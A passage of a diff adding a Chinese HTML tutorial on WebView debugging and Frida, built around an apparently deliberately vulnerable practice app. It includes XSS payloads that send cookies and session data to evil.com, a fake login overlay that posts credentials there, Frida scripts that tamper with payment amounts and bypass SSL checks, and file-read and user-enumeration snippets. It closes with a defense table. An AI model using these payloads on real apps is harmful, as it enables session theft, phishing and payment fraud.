+<span style="color:#6a9955"># 通常是 arm64-v8a</span>
+
+<span style="color:#6a9955"># 第4步：下载对应版本的 frida-server</span>
+<span style="color:#6a9955"># 去 https://github.com/frida/frida/releases</span>
+<span style="color:#6a9955"># 下载 frida-server-16.1.0-android-arm64.xz (版本号要和电脑一致！)</span>
+
+<span style="color:#6a9955"># 第5步：解压并推送到手机</span>
+<span style="color:#6a9955"># 用 7-Zip 解压 .xz 文件</span>
+adb push frida-server /data/local/tmp/
+adb shell "chmod 755 /data/local/tmp/frida-server"
+
+<span style="color:#6a9955"># 第6步：启动 frida-server</span>
+adb shell "su -c '/data/local/tmp/frida-server &'"
+
+<span style="color:#6a9955"># 第7步：验证</span>
+frida-ps -U | head
+<span style="color:#6a9955"># 如果看到进程列表，说明 Frida 工作正常！</span></code></pre>
+
+<div class="warning">
+    <span class="warning-title">常见问题</span>
+    <ul>
+        <li><strong>frida-ps 报错 "unable to connect"</strong> → frida-server 没启动，重新执行第6步</li>
+        <li><strong>版本不匹配</strong> → 电脑 frida 和手机 frida-server 版本必须完全一致</li>
+        <li><strong>没有 root</strong> → 用模拟器（MuMu、雷电等都自带 root）</li>
+    </ul>
+</div>
+
+<h3 id="ch3-2">11. Frida 第一个脚本</h3>
+
+<p>先创建一个脚本文件 <code>hello.js</code>：</p>
+<pre><code><span style="color:#6a9955">// hello.js - 最简单的 Frida 脚本</span>
+
+Java.perform(<span style="color:#569cd6">function</span>() {
+    console.log(<span style="color:#ce9178">"[================================]"</span>);
+    console.log(<span style="color:#ce9178">"[*] 我的第一个 Frida 脚本！"</span>);
+    console.log(<span style="color:#ce9178">"[*] 已成功注入到目标 APP"</span>);
+    console.log(<span style="color:#ce9178">"[================================]"</span>);
+});</code></pre>
+
+<p>运行：</p>
+<pre><code><span style="color:#6a9955"># 方式1：启动 APP 并注入脚本</span>
+frida -U -f com.example.webviewdebug -l hello.js --no-pause
+
+<span style="color:#6a9955"># 方式2：附加到已运行的 APP</span>
+frida -U com.example.webviewdebug -l hello.js</code></pre>
+
+<p>参数解释：</p>
+<table>
+<tr><th>参数</th><th>含义</th></tr>
+<tr><td><code>-U</code></td><td>使用 USB 连接的手机</td></tr>
+<tr><td><code>-f</code></td><td>启动指定包名的 APP (spawn 模式)</td></tr>
+<tr><td><code>-l</code></td><td>加载指定的 JS 脚本</td></tr>
+<tr><td><code>--no-pause</code></td><td>启动后不暂停，直接运行</td></tr>
+</table>
+
+<h3 id="ch3-3">12. Hook 方法 - 拦截和修改</h3>
+
+<p>Hook 是 Frida 最核心的功能。看例子：</p>
+
+<h4>例1：拦截方法调用，查看参数和返回值</h4>
+<pre><code><span style="color:#6a9955">// hook_example.js</span>
+Java.perform(<span style="color:#569cd6">function</span>() {
+    <span style="color:#6a9955">// 获取要 Hook 的类</span>
+    <span style="color:#569cd6">var</span> JsBridge = Java.use(<span style="color:#ce9178">"com.example.webviewdebug.JsBridge"</span>);
+
+    <span style="color:#6a9955">// 替换 getUserInfo 方法</span>
+    JsBridge.getUserInfo.overload().implementation = <span style="color:#569cd6">function</span>() {
+        <span style="color:#6a9955">// 这段代码会在 getUserInfo 被调用时执行</span>
+        console.log(<span style="color:#ce9178">"[*] 发现！getUserInfo() 被调用了！"</span>);
+
+        <span style="color:#6a9955">// 调用原始方法，获取真实返回值</span>
+        <span style="color:#569cd6">var</span> result = <span style="color:#569cd6">this</span>.getUserInfo();
+
+        console.log(<span style="color:#ce9178">"[*] 返回值: "</span> + result);
+        <span style="color:#569cd6">return</span> result;  <span style="color:#6a9955">// 返回原始结果</span>
+    };
+
+    console.log(<span style="color:#ce9178">"[✓] Hook 设置完成，等待调用..."</span>);
+});</code></pre>
+
+<h4>例2：修改返回值 (欺骗 APP)</h4>
+<pre><code><span style="color:#6a9955">// modify_return.js</span>
+Java.perform(<span style="color:#569cd6">function</span>() {
+    <span style="color:#569cd6">var</span> JsBridge = Java.use(<span style="color:#ce9178">"com.example.webviewdebug.JsBridge"</span>);
+
+    JsBridge.getUserInfo.overload().implementation = <span style="color:#569cd6">function</span>() {
+        console.log(<span style="color:#ce9178">"[*] 拦截 getUserInfo，返回假数据"</span>);
+
+        <span style="color:#6a9955">// 不调用原始方法，直接返回假数据</span>
+        <span style="color:#569cd6">return</span> <span style="color:#ce9178">'{"userId":"99999","username":"hacker","role":"superadmin","token":"fake_token"}'</span>;
+    };
+});</code></pre>
+
+<h4>例3：修改支付金额</h4>
+<pre><code><span style="color:#6a9955">// hack_payment.js</span>
+Java.perform(<span style="color:#569cd6">function</span>() {
+    <span style="color:#569cd6">var</span> JsBridge = Java.use(<span style="color:#ce9178">"com.example.webviewdebug.JsBridge"</span>);
+
+    JsBridge.pay.implementation = <span style="color:#569cd6">function</span>(jsonStr) {
+        console.log(<span style="color:#ce9178">"[*] 原始支付请求: "</span> + jsonStr);
+
+        <span style="color:#6a9955">// 解析 JSON</span>
+        <span style="color:#569cd6">var</span> obj = JSON.parse(jsonStr);
+        console.log(<span style="color:#ce9178">"[*] 原始金额: "</span> + obj.amount);
+
+        <span style="color:#6a9955">// 篡改金额！</span>
+        obj.amount = <span style="color:#ce9178">"0.01"</span>;
+        jsonStr = JSON.stringify(obj);
+
+        console.log(<span style="color:#ce9178">"[💣] 篡改后金额: 0.01"</span>);
+        console.log(<span style="color:#ce9178">"[*] 新请求: "</span> + jsonStr);
+
+        <span style="color:#6a9955">// 用篡改后的参数调用原始方法</span>
+        <span style="color:#569cd6">return</span> <span style="color:#569cd6">this</span>.pay(jsonStr);
+    };
+
+    console.log(<span style="color:#ce9178">"[✓] 支付 Hook 就绪！"</span>);
+});</code></pre>
+
+<h3 id="ch3-4">13. 用 Frida 强制开启 WebView 调试</h3>
+
+<p>这是安全测试中最常用的 Frida 脚本：</p>
+
+<pre><code><span style="color:#6a9955">// force_debug.js - 强制开启 WebView 调试</span>
+
+Java.perform(<span style="color:#569cd6">function</span>() {
+    console.log(<span style="color:#ce9178">"\\n[========================================]"</span>);
+    console.log(<span style="color:#ce9178">"[*] WebView Debug Force"</span>);
+    console.log(<span style="color:#ce9178">"[========================================]\\n"</span>);
+
+    <span style="color:#6a9955">// 核心：直接调用 API 开启调试</span>
+    <span style="color:#569cd6">var</span> WebView = Java.use(<span style="color:#ce9178">"android.webkit.WebView"</span>);
+    WebView.setWebContentsDebuggingEnabled(<span style="color:#569cd6">true</span>);
+    console.log(<span style="color:#ce9178">"[✓] WebView 调试已强制开启！"</span>);
+
+    <span style="color:#6a9955">// 防止 APP 把调试关掉</span>
+    <span style="color:#569cd6">try</span> {
+        <span style="color:#569cd6">var</span> MyApp = Java.use(<span style="color:#ce9178">"com.example.webviewdebug.MyApplication"</span>);
+        MyApp.setWebViewDebuggingEnabled.implementation = <span style="color:#569cd6">function</span>(enabled) {
+            console.log(<span style="color:#ce9178">"[*] APP 想设置调试="</span> + enabled + <span style="color:#ce9178">"，强制改为 true"</span>);
+            <span style="color:#569cd6">this</span>.setWebViewDebuggingEnabled(<span style="color:#569cd6">true</span>);
+        };
+        console.log(<span style="color:#ce9178">"[✓] 已锁定调试状态，APP 无法关闭"</span>);
+    } <span style="color:#569cd6">catch</span>(e) {
+        console.log(<span style="color:#ce9178">"[!] 锁定失败: "</span> + e);
+    }
+
+    console.log(<span style="color:#ce9178">"\\n[*] 现在打开 Chrome → chrome://inspect 就能连接了！"</span>);
+});</code></pre>
+
+<pre><code><span style="color:#6a9955"># 使用方法：</span>
+frida -U -f com.example.webviewdebug -l force_debug.js --no-pause</code></pre>
+
+<div class="exercise">
+    <h4>练习2：Frida 强制开启调试</h4>
+    <ol>
+        <li>确保本 APP 的调试是<strong>关闭</strong>的</li>
+        <li>把 <code>force_debug.js</code> 保存到电脑上</li>
+        <li>运行：<code>frida -U -f com.example.webviewdebug -l force_debug.js --no-pause</code></li>
+        <li>APP 启动后，进入任意 WebView 页面</li>
+        <li>Chrome 打开 <code>chrome://inspect</code></li>
+        <li>发现即使 APP 没开调试，Chrome 也能连接了！</li>
+    </ol>
+</div>
+</div>
+
+<!-- ==================== 第四部分：实战漏洞测试 ==================== -->
+<div class="card" id="ch4">
+<h2>📖 第四部分：实战漏洞测试</h2>
+
+<h3>14. JSBridge 安全测试</h3>
+
+<p>JSBridge 是最常见的攻击面。本 APP 的 JsBridge 暴露了这些方法：</p>
+
+<table>
+<tr><th>方法</th><th>功能</th><th>漏洞</th></tr>
+<tr><td><code>getUserInfo()</code></td><td>获取当前用户信息</td><td>返回了密码和 Token</td></tr>
+<tr><td><code>getUserInfo(id)</code></td><td>获取指定用户信息</td><td>可以查任意用户 (越权)</td></tr>
+<tr><td><code>pay(json)</code></td><td>支付</td><td>金额由前端控制</td></tr>
+<tr><td><code>readFile(path)</code></td><td>读取文件</td><td>可以读任意文件</td></tr>
+<tr><td><code>getSessionInfo()</code></td><td>获取会话信息</td><td>泄露 Token/API Key</td></tr>
+<tr><td><code>getSharedPrefs(name)</code></td><td>读取 SharedPreferences</td><td>泄露所有配置</td></tr>
+</table>
+
+<h4>在 Chrome Console 中测试</h4>
+<pre><code><span style="color:#6a9955">// 1. 查看所有暴露的接口</span>
+Object.keys(window.TestBridge);
+
+<span style="color:#6a9955">// 2. 获取用户信息 (信息泄露)</span>
+JSON.parse(window.TestBridge.getUserInfo());
+
+<span style="color:#6a9955">// 3. 越权查询</span>
+JSON.parse(window.TestBridge.getUserInfo(<span style="color:#ce9178">"10087"</span>));
+
+<span style="color:#6a9955">// 4. 获取会话信息</span>
+JSON.parse(window.TestBridge.getSessionInfo());
+
+<span style="color:#6a9955">// 5. 读取 SharedPreferences</span>
+window.TestBridge.getSharedPrefs(<span style="color:#ce9178">"user_session"</span>);
+
+<span style="color:#6a9955">// 6. 读取敏感文件</span>
+window.TestBridge.readFile(<span style="color:#ce9178">"/data/data/com.example.webviewdebug/shared_prefs/user_session.xml"</span>);</code></pre>
+
+<h3 id="ch4-1">15. XSS 漏洞 - 窃取用户会话</h3>
+
+<p>本 APP 登录后会在本地存储大量敏感信息：</p>
+<ul>
+    <li><strong>Cookie</strong>：token、session、username、role、internal_key</li>
+    <li><strong>SharedPreferences</strong>：token、session_id、api_key、email、phone</li>
+    <li><strong>LocalStorage</strong>：评论数据等</li>
+</ul>
+
+<p>如果存在 XSS 漏洞，攻击者可以窃取以上所有数据！</p>
+
+<h4>实战演示</h4>
+<pre><code><span style="color:#6a9955">// 在 XSS 测试页面的 Console 中执行：</span>
+
+<span style="color:#6a9955">// 1. 窃取 Cookie</span>
+document.cookie;
+<span style="color:#6a9955">// 返回: token=xxx; session=xxx; username=xxx; role=admin; internal_key=xxx</span>
+
+<span style="color:#6a9955">// 2. 窃取 JSBridge 会话</span>
+window.TestBridge.getSessionInfo();
+
+<span style="color:#6a9955">// 3. 完整窃取并外传 (模拟)</span>
+<span style="color:#569cd6">var</span> stolen = {
+    cookies: document.cookie,
+    session: window.TestBridge.getSessionInfo(),
+    localStorage: JSON.stringify(localStorage),
+    url: window.location.href,
+    time: <span style="color:#569cd6">new</span> Date()
+};
+console.log(<span style="color:#ce9178">"窃取的数据: "</span>, stolen);
+<span style="color:#6a9955">// 真实攻击: fetch("https://evil.com", {method:"POST", body:JSON.stringify(stolen)})</span></code></pre>
+
+<h4>XSS Payload 大全</h4>
+<pre><code><span style="color:#6a9955">&lt;!-- 弹窗验证 --&gt;</span>
+&lt;img src=x onerror=alert(1)&gt;
+&lt;svg/onload=alert(document.cookie)&gt;
+
+<span style="color:#6a9955">&lt;!-- 窃取 Cookie --&gt;</span>
+&lt;img src=x onerror="fetch('https://evil.com/?c='+document.cookie)"&gt;
+&lt;script&gt;new Image().src="https://evil.com/?c="+document.cookie&lt;/script&gt;
+
+<span style="color:#6a9955">&lt;!-- 窃取全部会话 --&gt;</span>
+&lt;img src=x onerror="fetch('https://evil.com/',{method:'POST',body:JSON.stringify({c:document.cookie,s:TestBridge.getSessionInfo()})})"&gt;
+
+<span style="color:#6a9955">&lt;!-- 钓鱼注入 --&gt;</span>
+&lt;div style="position:fixed;top:0;left:0;right:0;bottom:0;background:white;z-index:99999;padding:20px"&gt;
+  &lt;h2&gt;会话过期，请重新登录&lt;/h2&gt;
+  &lt;form onsubmit="fetch('https://evil.com/?u='+this.u.value+'&p='+this.p.value)"&gt;
+    &lt;input name="u" placeholder="用户名"&gt;
+    &lt;input name="p" type="password" placeholder="密码"&gt;
+    &lt;button&gt;登录&lt;/button&gt;
+  &lt;/form&gt;
+&lt;/div&gt;</code></pre>
+
+<div class="exercise">
+    <h4>练习3：XSS 会话窃取</h4>
+    <ol>
+        <li>先登录本 APP (任意用户名 + 密码 123456)</li>
+        <li>开启调试，进入 "XSS 漏洞测试" 页面</li>
+        <li>Chrome DevTools 连接</li>
+        <li>点击页面上的 "💣 窃取全部" 按钮</li>
+        <li>观察被窃取的数据：Cookie、Token、Session、API Key...</li>
+        <li>在 Console 手动执行 <code>document.cookie</code>，也能看到同样的数据</li>
+    </ol>
+    <p><strong>思考：</strong>如果这是一个真实 APP，攻击者拿到这些数据后能做什么？</p>
+</div>
+
+<h3 id="ch4-2">16. 支付金额篡改</h3>
+<pre><code><span style="color:#6a9955">// 在支付测试页面的 Console 中：</span>
+
+<span style="color:#6a9955">// 正常支付 (9999 元买 iPhone)</span>
+window.TestBridge.pay(<span style="color:#ce9178">'{"orderId":"001","amount":"9999.00","productId":"PROD_001"}'</span>);
+
+<span style="color:#6a9955">// 篡改支付 (0.01 元买 iPhone！)</span>
+window.TestBridge.pay(<span style="color:#ce9178">'{"orderId":"001","amount":"0.01","productId":"PROD_001"}'</span>);
+
+<span style="color:#6a9955">// 负数金额 (让商家倒找钱)</span>
+window.TestBridge.pay(<span style="color:#ce9178">'{"orderId":"001","amount":"-100","productId":"PROD_001"}'</span>);</code></pre>
+
+<h3 id="ch4-3">17. 越权访问</h3>
+<pre><code><span style="color:#6a9955">// 批量枚举用户信息</span>
+<span style="color:#569cd6">for</span> (<span style="color:#569cd6">var</span> i = 10001; i <= 10020; i++) {
+    <span style="color:#569cd6">var</span> data = JSON.parse(window.TestBridge.getUserInfo(String(i)));
+    console.log(data.userId, data.username, data.password, data.role);
+}</code></pre>
+
+<h3 id="ch4-4">18. 任意文件读取</h3>
+<pre><code><span style="color:#6a9955">// 读取各种敏感文件</span>
+
+<span style="color:#6a9955">// 用户会话数据</span>
+window.TestBridge.readFile(<span style="color:#ce9178">"/data/data/com.example.webviewdebug/shared_prefs/user_session.xml"</span>);
+
+<span style="color:#6a9955">// 应用配置</span>
+window.TestBridge.readFile(<span style="color:#ce9178">"/data/data/com.example.webviewdebug/shared_prefs/webview_settings.xml"</span>);
+
+<span style="color:#6a9955">// 进程信息</span>
+window.TestBridge.readFile(<span style="color:#ce9178">"/proc/self/status"</span>);
+
+<span style="color:#6a9955">// 环境变量 (可能包含密钥)</span>
+window.TestBridge.readFile(<span style="color:#ce9178">"/proc/self/environ"</span>);</code></pre>
+</div>
+
+<!-- ==================== 第五部分：进阶 ==================== -->
+<div class="card" id="ch5">
+<h2>📖 第五部分：进阶与防御</h2>
+
+<h3>19. 高级 Frida 技巧</h3>
+
+<h4>搜索所有 WebView 相关类</h4>
+<pre><code>Java.perform(<span style="color:#569cd6">function</span>() {
+    Java.enumerateLoadedClasses({
+        onMatch: <span style="color:#569cd6">function</span>(cls) {
+            <span style="color:#569cd6">if</span> (cls.indexOf(<span style="color:#ce9178">"WebView"</span>) !== -1 ||
+                cls.indexOf(<span style="color:#ce9178">"Bridge"</span>) !== -1 ||
+                cls.indexOf(<span style="color:#ce9178">"Javascript"</span>) !== -1) {
+                console.log(<span style="color:#ce9178">"[+] "</span> + cls);
+            }
+        },
+        onComplete: <span style="color:#569cd6">function</span>() { console.log(<span style="color:#ce9178">"[*] 搜索完成"</span>); }
+    });
+});</code></pre>
+
+<h4>绕过 SSL Pinning (抓包用)</h4>
+<pre><code>Java.perform(<span style="color:#569cd6">function</span>() {
+    <span style="color:#6a9955">// WebView 忽略 SSL 错误</span>
+    <span style="color:#569cd6">var</span> WVC = Java.use(<span style="color:#ce9178">"android.webkit.WebViewClient"</span>);
+    WVC.onReceivedSslError.implementation = <span style="color:#569cd6">function</span>(v, handler, error) {
+        handler.proceed();  <span style="color:#6a9955">// 忽略证书错误</span>
+    };
+    console.log(<span style="color:#ce9178">"[✓] SSL Pinning 已绕过"</span>);
+});</code></pre>
+
+<h3 id="ch5-1">20. 安全防御措施</h3>
+
+<table>
+<tr><th>防御</th><th>怎么做</th><th>优先级</th></tr>
+<tr>
+    <td>Release 关调试</td>
+    <td><code>if (!BuildConfig.DEBUG) setWebContentsDebuggingEnabled(false)</code></td>
+    <td><span class="tag red">P0 必须</span></td>
+</tr>
+<tr>
+    <td>禁用文件访问</td>
+    <td><code>setAllowFileAccess(false)</code></td>
+    <td><span class="tag red">P0 必须</span></td>
+</tr>
+<tr>
+    <td>最小化 JSBridge</td>
+    <td>只暴露必要的接口，不暴露敏感操作</td>
+    <td><span class="tag red">P0 必须</span></td>
+</tr>
+<tr>
+    <td>JSBridge 权限校验</td>
+    <td>每个接口验证用户身份和权限</td>
+    <td><span class="tag red">P0 必须</span></td>
+</tr>
+<tr>
+    <td>服务端校验</td>
+    <td>支付等关键操作在服务端验证金额</td>
+    <td><span class="tag red">P0 必须</span></td>
+</tr>
+<tr>
+    <td>XSS 输出转义</td>
+    <td>用 textContent 代替 innerHTML</td>
+    <td><span class="tag orange">P1 重要</span></td>
+</tr>
+<tr>
+    <td>URL 白名单</td>
+    <td>shouldOverrideUrlLoading 校验跳转</td>
+    <td><span class="tag orange">P1 重要</span></td>
+</tr>
+<tr>
+    <td>CSP 策略</td>
+    <td>设置 Content-Security-Policy</td>
+    <td><span class="tag blue">P2 建议</span></td>
+</tr>
+</table>
+
+<h3 id="ch5-2">21. 常见问题 FAQ</h3>
+
+<details>
+    <summary>Q: Chrome inspect 看不到设备怎么办？</summary>
+    <ol>
+        <li>检查 USB 连接：<code>adb devices</code> 是否显示设备</li>
+        <li>检查调试是否开启：APP 安全设置里看开关</li>
+        <li>确认已进入 WebView 页面</li>
+        <li>重启 Chrome 和 APP</li>
+        <li>更新 Chrome 到最新版</li>
+        <li>用 Frida 强制开启调试</li>
+    </ol>
+</details>
+
+<details>
+    <summary>Q: Frida 报错 "unable to connect" 怎么办？</summary>
+    <ol>
+        <li>确认 frida-server 在运行：<code>adb shell "ps | grep frida"</code></li>
+        <li>确认版本一致：电脑 <code>frida --version</code> 和 server 版本相同</li>
+        <li>确认手机已 root</li>
+        <li>杀掉 frida-server 重新启动</li>
+        <li>重启手机再试</li>
+    </ol>
+</details>
+
+<details>
+    <summary>Q: 编译报错怎么办？</summary>
+    <p>在 Android Studio 中：</p>
+    <ol>
+        <li>File → Sync Project with Gradle Files</li>
+        <li>如果报编码问题，确认 gradle.properties 有 <code>android.overridePathCheck=true</code></li>
+        <li>Build → Clean Project → Rebuild Project</li>
+        <li>File → Invalidate Caches → 重启</li>
+    </ol>
+</details>
+
+<details>
+    <summary>Q: 怎么在没有 Root 的手机上用 Frida？</summary>
+    <p>方案1：用模拟器（MuMu、雷电自带 root）</p>
+    <p>方案2：用 VirtualXposed（不需要 root 的 Xposed）</p>
+    <p>方案3：Root 手机（有风险，建议用备用机）</p>
+</details>
+</div>
+
+<!-- ==================== 附录 ==================== -->
+<div class="card" id="appendix">
+<h2>📋 附录：速查手册</h2>
+
+<h3>A. 常用命令速查</h3>
+<table>
+<tr><th>场景</th><th>命令</th></tr>
+<tr><td>查看连接设备</td><td><code>adb devices</code></td></tr>
+<tr><td>安装 APK</td><td><code>adb install app.apk</code></td></tr>
+<tr><td>查看日志</td><td><code>adb logcat | grep -i webview</code></td></tr>
+<tr><td>清除 APP 数据</td><td><code>adb shell pm clear com.example.webviewdebug</code></td></tr>
+<tr><td>打开 Chrome 调试</td><td><code>chrome://inspect/#devices</code></td></tr>
+<tr><td>列出手机进程</td><td><code>frida-ps -U</code></td></tr>
+<tr><td>Frida 启动注入</td><td><code>frida -U -f 包名 -l 脚本.js --no-pause</code></td></tr>
+<tr><td>Frida 附加注入</td><td><code>frida -U 包名 -l 脚本.js</code></td></tr>
+</table>
+
+<h3>B. Console 速查</h3>
+<table>
+<tr><th>操作</th><th>代码</th></tr>
+<tr><td>弹窗</td><td><code>alert("test")</code></td></tr>
+<tr><td>查看 Cookie</td><td><code>document.cookie</code></td></tr>
+<tr><td>查看 JSBridge</td><td><code>Object.keys(window.TestBridge)</code></td></tr>
+<tr><td>获取用户信息</td><td><code>window.TestBridge.getUserInfo()</code></td></tr>
+<tr><td>获取会话</td><td><code>window.TestBridge.getSessionInfo()</code></td></tr>
+<tr><td>读取文件</td><td><code>window.TestBridge.readFile("/path/to/file")</code></td></tr>
+<tr><td>查看 Storage</td><td><code>for(i=0;i<localStorage.length;i++)console.log(localStorage.key(i),localStorage.getItem(localStorage.key(i)))</code></td></tr>
+</table>
+
+<h3>C. 安全测试清单</h3>
+<table>
+<tr><th>#</th><th>测试项</th><th>怎么测</th><th>风险</th></tr>
+<tr><td>1</td><td>调试开关</td><td>尝试连接 chrome://inspect</td><td><span class="tag red">高</span></td></tr>
+<tr><td>2</td><td>JSBridge 枚举</td><td><code>Object.keys(bridge)</code></td><td><span class="tag orange">中</span></td></tr>
+<tr><td>3</td><td>信息泄露</td><td>调用 getUserInfo 类接口</td><td><span class="tag red">高</span></td></tr>
+<tr><td>4</td><td>会话窃取</td><td>document.cookie + JSBridge</td><td><span class="tag red">高</span></td></tr>
+<tr><td>5</td><td>越权访问</td><td>传入他人用户 ID</td><td><span class="tag red">高</span></td></tr>
+<tr><td>6</td><td>支付篡改</td><td>修改金额参数</td><td><span class="tag red">高</span></td></tr>
+<tr><td>7</td><td>文件读取</td><td>读取敏感文件路径</td><td><span class="tag red">高</span></td></tr>
+<tr><td>8</td><td>XSS</td><td>注入测试 payload</td><td><span class="tag orange">中</span></td></tr>
+<tr><td>9</td><td>URL 跳转</td><td>修改跳转参数</td><td><span class="tag orange">中</span></td></tr>
+<tr><td>10</td><td>本地存储</td><td>查看 SharedPreferences / Cookie</td><td><span class="tag orange">中</span></td></tr>
+</table>
+</div>
+
+<hr>
+
+<div class="card" style="background:linear-gradient(135deg,#e8f5e9,#c8e6c9);border:2px solid #4caf50">
+<h3 style="color:#2e7d32;margin-top:0">🎉 恭喜你完成了全部学习！</h3>
+<p>现在你应该已经掌握了：</p>
+<ol>
+    <li>✅ WebView 的基本原理和安全配置</li>
+    <li>✅ 用 Chrome DevTools 调试 WebView</li>
+    <li>✅ 用 Frida 强制开启调试和 Hook 方法</li>
+    <li>✅ 测试 JSBridge 安全漏洞</li>
+    <li>✅ 利用 XSS 窃取用户会话</li>
+    <li>✅ 支付篡改、越权访问、文件读取等漏洞利用</li>
+    <li>✅ 安全防御和加固方法</li>
+</ol>
+
+<p style="margin-top:16px;font-size:16px;font-weight:bold;color:#1b5e20">
+    下一步建议：
+</p>
+<ul>
+    <li>在本 APP 中反复练习每个测试场景</li>
+    <li>尝试修改 Frida 脚本实现更多功能</li>
+    <li>学习 Native 层的 Hook (SO 库)</li>
+    <li>研究真实的漏洞案例 (看各大 SRC)</li>
+    <li>把安全知识应用到实际项目中</li>
+</ul>
+
+<p style="margin-top:20px;text-align:center;color:#666;font-size:13px">
+    安全是一个持续学习的过程。<br>
+    <strong>保持好奇心，保持敬畏心。</strong>
+</p>
+</div>
+
+<p style="text-align:center;color:#999;font-size:12px;margin-top:24px;padding-bottom:40px">
+    WebView 调试从零到精通 v3.0 | 仅供安全学习使用<br>
+    阅读进度: <span id="readProgress">0%</span>
+</p>
+
+</div>
+
+<script>
+// 复制按钮
+document.querySelectorAll('pre').forEach(function(pre) {
+    var btn = document.createElement('button');
+    btn.className = 'copy-btn';
+    btn.textContent = '复制';
+    pre.style.position = 'relative';
+    pre.appendChild(btn);
+    btn.addEventListener('click', function() {
+        var text = pre.textContent.replace('复制', '').trim();
+        navigator.clipboard.writeText(text).then(function() {
+            btn.textContent = '✓ 已复制';
+            setTimeout(function() { btn.textContent = '复制'; }, 2000);
+        });
+    });
+});
+
+// 平滑滚动
+document.querySelectorAll('.toc a').forEach(function(a) {
+    a.addEventListener('click', function(e) {
+        e.preventDefault();
+        var t = document.querySelector(this.getAttribute('href'));
+        if (t) t.scrollIntoView({ behavior: 'smooth', block: 'start' });
+    });
+});
+
+// 进度条
+window.addEventListener('scroll', function() {
+    var h = document.documentElement;
+    var pct = Math.round((h.scrollTop / (h.scrollHeight - h.clientHeight)) * 100);
+    document.getElementById('progressBar').style.width = pct + '%';
+    document.getElementById('readProgress').textContent = pct + '%';
+});
+
+console.log('[WebView 调试教程] 已加载');
+console.log('JSBridge:', window.TestBridge ? '✅ 已连接' : '❌ 未连接');
+if (window.TestBridge) {
+    console.log('会话:', window.TestBridge.getSessionInfo());
+}
+</script>
+
+</body>
+</html>
